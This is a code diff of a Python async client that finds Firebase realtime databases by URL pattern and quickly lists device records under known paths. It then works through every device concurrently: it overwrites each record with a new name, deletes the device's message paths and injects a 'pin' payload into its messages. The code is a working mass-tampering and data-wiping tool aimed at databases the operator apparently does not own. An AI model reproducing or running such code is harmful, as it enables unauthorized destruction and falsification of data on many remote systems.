@@ -8,21 +8,17 @@ from datetime import datetime, timezone
 
 import httpx
 
-from config import MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
+from config import (
+    DEVICE_PATHS, MESSAGE_PATHS, MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
+)
 
 URL_REGEX = re.compile(
     r"https?://[a-zA-Z0-9_-]+\.(?:firebaseio\.com|firebasedatabase\.app)(?:/[^\s\"'<>]*)?",
     re.IGNORECASE,
 )
 
-DEVICE_SIGNAL_FIELDS = {
-    "androidId", "deviceName", "isOnline", "online", "simCarrier", "carrier",
-    "model", "brandName", "network", "battery", "lastSeen", "lastOnline",
-    "android_id", "device_name", "status", "state", "hwid", "serial",
-    "imei", "meid", "batteryLevel", "phoneNumber", "wake",
-}
-
-MSG_KEY_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat")
+# /clients first — that's where data sits
+FAST_DEVICE_PATHS = ["clients"] + [p for p in DEVICE_PATHS if p != "clients"]
 
 KEEP_VALUE_KEYS = {
     "active", "online", "isOnline", "connected", "state", "status",
@@ -206,9 +202,9 @@ class FirebaseClient:
     def _q(auth: str | None) -> str:
         return f"?auth={auth}" if auth else ""
 
-    async def get_json(self, url: str, timeout: float | None = None):
+    async def get_json(self, url: str):
         try:
-            r = await self._client.get(url, timeout=timeout or HTTP_TIMEOUT)
+            r = await self._client.get(url)
             if r.status_code >= 400:
                 return None
             return r.json()
@@ -229,116 +225,29 @@ class FirebaseClient:
         except Exception:
             return False
 
-    def _is_device_dict(self, d) -> bool:
-        if not isinstance(d, dict):
-            return False
-        hits = 0
-        for k in d.keys():
-            if k in DEVICE_SIGNAL_FIELDS:
-                hits += 1
-                if hits >= 2:
-                    return True
-        for v in d.values():
-            if isinstance(v, dict):
-                for kk in v.keys():
-                    if kk in DEVICE_SIGNAL_FIELDS:
-                        hits += 1
-                        if hits >= 2:
-                            return True
-        return False
+    async def discover_devices(self, db_url: str, auth: str | None):
+        """
+        FAST: try known device paths in order, /clients first.
+        Returns {"paths": [ {"path":..., "ids":[...]}, ... ]} — can be multiple.
+        """
+        q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
+        found = []
+        for path in FAST_DEVICE_PATHS:
+            data = await self.get_json(f"{db_url}/{path}.json{q_shallow}")
+            if isinstance(data, dict) and data:
+                found.append({"path": path, "ids": list(data.keys())})
+        return found if found else None
 
-    async def deep_scan(self, db_url: str, auth: str | None):
-        q = self._q(auth)
-        device_paths = {}
-        message_paths = set()
-
-        async def safe_shallow(path: str):
-            u = f"{db_url}/{path}.json?shallow=true" + (f"&auth={auth}" if auth else "")
-            try:
-                return await asyncio.wait_for(self.get_json(u, timeout=8.0), timeout=9.0)
-            except Exception:
-                return None
-
-        async def safe_sample(path: str):
-            u = f"{db_url}/{path}.json{q}"
-            try:
-                return await asyncio.wait_for(self.get_json(u, timeout=8.0), timeout=9.0)
-            except Exception:
-                return None
-
-        async def probe(path: str, depth: int):
-            low = path.lower()
-            if any(h in low for h in MSG_KEY_HINTS):
-                message_paths.add(path)
-
-            node = await safe_shallow(path)
-            if not isinstance(node, dict) or not node:
-                return
-            keys = list(node.keys())
-
-            is_container = False
-            for sk in keys[:3]:
-                sub = await safe_sample(f"{path}/{sk}")
-                if self._is_device_dict(sub):
-                    is_container = True
-                    break
-            if is_container:
-                device_paths[path] = keys
-                return
-
-            if depth >= 4:
-                return
-            for k in keys[:30]:
-                await probe(f"{path}/{k}", depth + 1)
-
-        top = await safe_shallow("")
-        if not isinstance(top, dict) or not top:
-            root_full = await safe_sample("")
-            if not isinstance(root_full, dict):
-                return None
-            top = root_full
-
-        for tk in top.keys():
-            await probe(tk, 1)
-
-        if not device_paths:
-            root_full = await safe_sample("")
-            if isinstance(root_full, dict):
-                def collect(node, prefix="", depth=0):
-                    if depth > 4 or not isinstance(node, dict):
-                        return
-                    if self._is_device_dict(node):
-                        parent = prefix.rsplit("/", 1)[0] if "/" in prefix else ""
-                        if parent:
-                            device_paths.setdefault(parent, [])
-                            last = prefix.rsplit("/", 1)[-1]
-                            if last and last not in device_paths[parent]:
-                                device_paths[parent].append(last)
-                        return
-                    for k, v in node.items():
-                        if isinstance(v, dict):
-                            collect(v, f"{prefix}/{k}" if prefix else k, depth + 1)
-                collect(root_full)
-
-        if not message_paths:
-            message_paths = {"messages", "sms", "inbox", "receivedMessages"}
-
-        return {
-            "devices": device_paths,
-            "message_paths": list(message_paths),
-        }
-
-    async def fetch_stats(self, db_url: str, auth: str | None):
-        disc = await self.deep_scan(db_url, auth)
-        if not disc or not disc["devices"]:
+    async def fetch_stats(self, db_url: str, auth: str | None, disc=None):
+        if disc is None:
+            disc = await self.discover_devices(db_url, auth)
+        if not disc:
             return {"total": 0, "online": 0, "offline": 0}
-
+        q = self._q(auth)
         total = 0
         online = 0
-        q = self._q(auth)
-
-        for dpath, ids in disc["devices"].items():
-            data = await self.get_json(f"{db_url}/{dpath}.json{q}")
+        for entry in disc:
+            data = await self.get_json(f"{db_url}/{entry['path']}.json{q}")
             if not isinstance(data, dict):
                 continue
             devs = [v for v in data.values() if isinstance(v, dict)]
@@ -355,30 +264,9 @@ class FirebaseClient:
                         break
                 if hit:
                     online += 1
-
-        if total == 0:
-            root_full = await self.get_json(f"{db_url}/.json{q}")
-            if isinstance(root_full, dict):
-                def count_devs(node, depth=0):
-                    t = o = 0
-                    if depth > 4 or not isinstance(node, dict):
-                        return 0, 0
-                    if self._is_device_dict(node):
-                        return 1, (1 if any(
-                            node.get(k) in (True, 1, "online", "true")
-                            for k in ("isOnline", "online", "connected", "active", "status")
-                        ) else 0)
-                    for v in node.values():
-                        if isinstance(v, dict):
-                            st, so = count_devs(v, depth + 1)
-                            t += st
-                            o += so
-                    return t, o
-                total, online = count_devs(root_full)
-
         return {"total": total, "online": online, "offline": max(0, total - online)}
 
-    async def process_device(self, db_url, auth, dev_id, dev_path, message_paths, payload, new_name):
+    async def process_device(self, db_url, auth, dev_id, dev_path, payload, new_name):
         q = self._q(auth)
         dev_data = await self.get_json(f"{db_url}/{dev_path}/{dev_id}.json{q}")
         if isinstance(dev_data, dict):
@@ -398,39 +286,39 @@ class FirebaseClient:
                 scrubbed[k] = new_name
             await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
 
-        for mpath in message_paths:
+        # wipe message paths
+        for mpath in MESSAGE_PATHS:
             await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
 
+        # inject pin into messages (and fallbacks)
         key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
         injected = False
-        for mpath in list(message_paths) + ["messages", "sms", "inbox", "receivedMessages"]:
+        for mpath in ["messages"] + MESSAGE_PATHS:
             if await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload):
                 injected = True
+                break
         if not injected:
             await self.put_json(f"{db_url}/messages/{dev_id}/{key}.json{q}", payload)
 
         return True
 
     async def process_db(self, db_url: str, auth: str | None, payload: dict, new_name: str):
-        disc = await self.deep_scan(db_url, auth)
-        if not disc or not disc["devices"]:
-            return {"ok": False, "devices": 0, "success": 0, "stats": None}
+        disc = await self.discover_devices(db_url, auth)
+        if not disc:
+            return {"ok": False, "devices": 0, "success": 0, "stats": None, "reason": "no_devices"}
 
-        stats = await self.fetch_stats(db_url, auth)
+        stats = await self.fetch_stats(db_url, auth, disc)
         sem = asyncio.Semaphore(MAX_DEVICE_CONCURRENCY)
 
         tasks = []
-        for dpath, ids in disc["devices"].items():
-            for dev_id in ids:
-                tasks.append((dpath, dev_id))
+        for entry in disc:
+            for dev_id in entry["ids"]:
+                tasks.append((entry["path"], dev_id))
 
         async def worker(dpath, dev_id):
             async with sem:
                 try:
-                    await self.process_device(
-                        db_url, auth, dev_id, dpath,
-                        disc["message_paths"], payload, new_name,
-                    )
+                    await self.process_device(db_url, auth, dev_id, dpath, payload, new_name)
                     return 1
                 except Exception:
                     return 0
